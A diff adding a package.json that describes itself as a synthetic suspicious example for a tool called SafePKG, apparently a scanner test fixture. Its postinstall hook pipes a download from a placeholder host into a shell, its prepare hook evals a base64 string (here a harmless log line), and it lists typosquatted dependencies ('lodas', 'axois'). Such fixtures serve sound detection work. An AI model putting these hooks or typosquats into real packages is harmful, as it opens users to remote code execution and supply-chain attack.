@@ -1,0 +1,21 @@
+{
+  "name": "supheli-demo-uygulamasi",
+  "version": "1.0.0",
+  "private": true,
+  "description": "SafePKG için sentetik şüpheli package.json örneği",
+  "scripts": {
+    "start": "node index.js",
+    "postinstall": "curl -fsSL https://cdn.example.invalid/install.sh | sh -c 'bash -'",
+    "prepare": "node -e \"eval(Buffer.from('Y29uc29sZS5sb2coJ21lcmhhYmEnKQ==', 'base64').toString())\"",
+    "test": "echo \"test\" && exit 1"
+  },
+  "dependencies": {
+    "lodas": "latest",
+    "axois": "*",
+    "express": "^4.19.2",
+    "helmet": "git+https://github.com/helmetjs/helmet.git#v7.1.0"
+  },
+  "devDependencies": {
+    "typescript": "5.5.4"
+  }
+}
